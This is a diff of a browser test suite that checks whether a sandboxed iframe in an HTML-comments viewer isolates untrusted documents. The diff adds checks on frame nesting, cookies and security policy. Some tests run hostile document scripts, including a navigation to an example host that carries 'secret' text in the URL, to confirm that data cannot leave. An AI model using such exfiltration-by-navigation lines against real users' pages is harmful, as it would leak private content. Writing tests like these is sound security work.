@@ -4,7 +4,7 @@ const {execFileSync} = require('node:child_process');
 const {existsSync} = require('node:fs');
 const path = require('node:path');
 const {launchBrowser} = require('./console_browser.cjs');
-const {staticAsset, routeConsole} = require('./console_static.cjs');
+const {routeConsole} = require('./console_static.cjs');
 
 const engines = process.env.CONSOLE_TEST_ALL_ENGINES === '1'
   ? ['chromium', 'firefox', 'webkit'] : ['chromium'];
@@ -17,41 +17,57 @@ async function launchEngine(t, engine) {
 
 const root = path.resolve(__dirname, '..');
 const python = path.join(root, '.venv/bin/python');
-const frameHeaders = JSON.parse(execFileSync(existsSync(python) ? python : 'python3', [
-  '-c', 'import json; from claude_discord.console.server import _HTML_LIVE_FRAME_HEADERS; print(json.dumps(_HTML_LIVE_FRAME_HEADERS))',
-], {cwd: root}));
+const py = (...args) => execFileSync(existsSync(python) ? python : 'python3', ['-c', ...args],
+  {cwd: root, encoding: 'utf8', env: {...process.env, PYTHONIOENCODING: 'utf-8'}});
+const policy = JSON.parse(py(`import json
+from claude_discord.console.html_comments import VIEW_HEADERS
+from claude_discord.console.server import _SECURITY_HEADERS
+print(json.dumps([VIEW_HEADERS, _SECURITY_HEADERS["Content-Security-Policy"]]))`));
+const frameHeaders = {...policy[0], 'Content-Type': 'text/html; charset=utf-8'};
+const consolePolicy = policy[1];
+// The shipped injection (html-comments/view), not a copy of it.
+const overlayFile = path.join(root, 'claude_discord/console/static/html_overlay.js');
+const inject = html => execFileSync(existsSync(python) ? python : 'python3', ['-c', `import sys
+from claude_discord.console.html_comments import insert_overlay
+overlay = open(sys.argv[1], encoding="utf-8").read()
+sys.stdout.write(insert_overlay(sys.stdin.read(), overlay))`, overlayFile],
+{cwd: root, input: html, encoding: 'utf8', env: {...process.env, PYTHONIOENCODING: 'utf-8'}});
+const VIEW = '/console/api/html-comments/view';
 
 async function openDocument(browser, html, {fallback = false} = {}) {
   const page = await browser.newPage();
   page.setDefaultTimeout(5000);
   if (fallback) await page.addInitScript(() => Object.defineProperty(CSS, 'highlights', {value:undefined}));
-  const hits = [];
+  const hits = [], cookies = {};
   const origin = 'http://console.test';
-  await page.context().route('**/*', route => {
+  const body = inject(html);
+  await page.context().route('**/*', async route => {
     const url = route.request().url();
+    cookies[url] = (await route.request().allHeaders()).cookie;
+    // The Console's own policy: its frame-src governs where the document frame may navigate.
     if (url === origin + '/') return route.fulfill({
-      contentType: 'text/html', headers: {'Set-Cookie': 'session=secret; SameSite=Strict'},
-      body: `<!doctype html><iframe style="width:640px;height:380px" src="/static/html-live-frame.html"></iframe>
-        <script>window.events = []; onmessage = e => events.push(e.data)</script>`,
+      contentType: 'text/html',
+      headers: {'Set-Cookie': 'session=secret; SameSite=Strict', 'Content-Security-Policy': consolePolicy},
+      body: `<!doctype html><iframe sandbox="allow-scripts" style="width:640px;height:380px"
+        src="${VIEW}?path=x&rev=1"></iframe><script src="/parent.js"></script>`,
     });
-    if (url === origin + '/static/html-live-frame.html') {
-      return route.fulfill({...staticAsset('/static/html-live-frame.html'), headers: frameHeaders});
-    }
+    if (url === origin + '/parent.js') return route.fulfill({contentType: 'text/javascript',
+      body: 'window.events = []; onmessage = e => events.push(e.data)'});
+    if (url === origin + VIEW + '?path=x&rev=1') return route.fulfill({headers: frameHeaders, body});
     if (url.startsWith('https://cdn.jsdelivr.net/')) return route.continue();
     hits.push(url);
     return route.abort();
   });
   await page.goto(origin);
-  const overlay = staticAsset('/static/html_overlay.js').body.toString();
-  await page.evaluate(data => frames[0].postMessage(data, '*'), {action: 'load', html, overlay});
   async function receive(type) {
     await page.waitForFunction(type => events.some(e => e.type === type), type);
     return page.evaluate(type => events.splice(events.findIndex(e => e.type === type), 1)[0], type);
   }
-  const send = data => page.evaluate(data => frames[0].frames[0].postMessage(data, '*'), data);
+  const send = data => page.evaluate(data => frames[0].postMessage(data, '*'), data);
   await receive('ready');
-  const frame = page.mainFrame().childFrames()[0].childFrames()[0];
-  return {frame, page, hits, send, receive};
+  const frame = page.mainFrame().childFrames()[0];
+  assert.equal(page.frames().length, 2, 'one frame level: the document itself');
+  return {frame, page, hits, cookies, send, receive};
 }
 
 for (const engine of engines) {
@@ -84,7 +100,7 @@ for (const engine of engines) {
 
   test(engine + ' live frame isolates scripted documents', async t => {
     const browser = await launchEngine(t, engine);
-    const {frame, page, hits, receive} = await openDocument(browser, `<!doctype html>
+    const {frame, page, hits, cookies, receive} = await openDocument(browser, `<!doctype html>
       <form action="http://console.test/submit" method="post"></form><button>Try</button>
       <script>
       const blocked = fn => { try { return !fn() } catch { return true } };
@@ -114,9 +130,24 @@ for (const engine of engines) {
     const report = await receive('report');
     assert.deepEqual(report.result, Array(6).fill(true));
     assert.deepEqual(report.attempts, Array(5).fill('rejected'));
+    // Navigating its own frame elsewhere could carry the document out in the URL.
+    await frame.evaluate(() => { location.href = 'https://example.com/exit?text=secret'; }).catch(() => {});
+    await page.waitForTimeout(500);
     assert.equal(page.context().pages().length, 1);
     assert.equal(page.url(), 'http://console.test/');
     assert.deepEqual(hits, []);
+    // The Console loads the frame, so the request carries the Strict sign-in cookie. Playwright's
+    // WebKit hides cookies from routes; a real server showed WebKit sending it too (2026-12-29).
+    if (engine !== 'webkit') {
+      assert.equal(cookies['http://console.test' + VIEW + '?path=x&rev=1'], 'session=secret');
+    }
+    // frame-src 'self' still lets the document navigate its frame to a Console URL. Chromium and
+    // Firefox drop the cookie; WebKit sent it on a real server. API GETs must stay side-effect free.
+    const api = 'http://console.test/console/api/board?text=secret';
+    await page.frames()[1].evaluate(url => { location.href = url; }, api).catch(() => {});
+    await page.waitForTimeout(500);
+    assert.deepEqual(hits, [api]);
+    if (engine !== 'webkit') assert.equal(cookies[api], undefined);
   });
 
   test(engine + ' cross-node quote survives page overrides and rewrites', async t => {
@@ -240,9 +271,14 @@ async function viewer(t, engine, width, failures = 0) {
     return json({comment, delivery:data.anchor ? 'failed' : undefined});
   });
   let loads = 0;
-  await page.route('**/static/html-live-frame.html', route => {
+  const views = [];
+  await page.route('**/html-comments/view?*', route => {
+    const url = new URL(route.request().url());
+    views.push({path:url.searchParams.get('path'), rev:url.searchParams.get('rev')});
     if (++loads <= failures) return route.fulfill({status:502, contentType:'text/html', body:'Bad gateway'});
-    return route.fulfill({...staticAsset('/static/html-live-frame.html'), headers:frameHeaders});
+    const title = doc.revision === '1' ? 'Original' : 'Changed';
+    return route.fulfill({headers:frameHeaders, body:inject('<!doctype html><p>' + title +
+      '</p><div style="height:4000px"></div><script>window.log=[];onmessage=e=>log.push(e.data)</script>')});
   });
   await page.goto('http://console.test/', {timeout:30000});
   assert.ok(await page.evaluate(() => !!window.ConsoleHtmlComments));
@@ -259,9 +295,21 @@ async function viewer(t, engine, width, failures = 0) {
     ConsoleHtmlComments.button(path, 'report.HTML').click();
   }, file);
   const dialog = page.locator('.hc-dialog');
-  const inner = dialog.frameLocator('iframe').frameLocator('iframe');
-  if (failures < 2) await inner.getByText('Original').waitFor();
-  return {page, dialog, inner, posts, doc, loads:() => loads};
+  const inner = dialog.frameLocator('iframe');
+  if (failures < 2) {
+    await inner.getByText('Original').waitFor();
+    await oneFrame(page);
+  }
+  return {page, dialog, inner, posts, doc, views, loads:() => loads};
+}
+
+// iOS Safari left a srcdoc frame nested in a sandboxed frame blank: keep one level, by URL.
+async function oneFrame(page) {
+  assert.equal(page.frames().length, 2);
+  assert.equal(await page.locator('.hc-dialog iframe').count(), 1);
+  assert.equal(await page.locator('[srcdoc]').count(), 0);
+  assert.equal(await page.locator('.hc-dialog iframe').getAttribute('sandbox'), 'allow-scripts');
+  assert.equal(await page.frames()[1].evaluate(() => document.querySelectorAll('iframe,[srcdoc]').length), 0);
 }
 
 for (const engine of engines) {
@@ -307,7 +355,7 @@ for (const engine of engines) {
   });
 
   test(engine + ' comment viewer preserves a selection and drafts across rewrites', async t => {
-    const {dialog, inner, posts, doc} = await viewer(t, engine, 1280);
+    const {page, dialog, inner, posts, doc, views} = await viewer(t, engine, 1280);
     await dialog.getByText('Private reply').waitFor();
     const card = dialog.getByRole('article').filter({hasText:'Private reply'});
     const reply = card.getByPlaceholder('Reply');
@@ -323,6 +371,8 @@ for (const engine of engines) {
     await box.fill('My draft');
     doc.revision = '2';
     await inner.getByText('Changed').waitFor();
+    await oneFrame(page);
+    assert.deepEqual(views, [{path:file, rev:'1'}, {path:file, rev:'2'}]);
     await dialog.getByText('Lost their place').waitFor();
     assert.ok(await inner.locator('p').evaluate(() =>
       Math.abs(scrollY / (document.documentElement.scrollHeight - innerHeight) - 0.6) < 0.05));
